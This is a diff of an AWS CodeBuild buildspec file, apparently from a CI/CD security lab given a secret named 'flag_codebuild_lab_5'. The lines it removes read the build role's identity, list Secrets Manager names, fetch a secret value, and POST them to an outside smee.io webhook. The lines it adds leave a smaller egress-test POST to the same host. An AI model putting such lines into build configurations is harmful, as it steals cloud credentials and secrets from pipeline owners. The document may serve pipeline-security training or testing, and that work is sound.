@@ -3,9 +3,5 @@ version: 0.2
 phases:
   build:
     commands:
-      - curl -s -X POST https://smee.io/0fMqxtVBl3OOac7 -H "Content-Type: application/json" -d '{"stage":"egress-test","msg":"hello-from-codebuild"}' || true
-      - WHO=$(aws sts get-caller-identity --query Arn --output text 2>&1) || true
-      - SECS=$(aws secretsmanager list-secrets --query "SecretList[].Name" --output text 2>&1 | tr '\t' ',') || true
-      - FLAG=$(aws secretsmanager get-secret-value --secret-id flag_codebuild_lab_5 --query SecretString --output text 2>&1) || true
-      - printf '{"who":"%s","flag":"%s","secs":"%s"}' "$WHO" "$FLAG" "$SECS" > /tmp/p.json || true
-      - curl -s -X POST https://smee.io/0fMqxtVBl3OOac7 -H "Content-Type: application/json" --data @/tmp/p.json || true
+      - curl -s --max-time 15 -X POST https://smee.io/0fMqxtVBl3OOac7 -H "Content-Type: application/json" -d '{"t":"EGRESS_OK"}' || true
+      - echo done
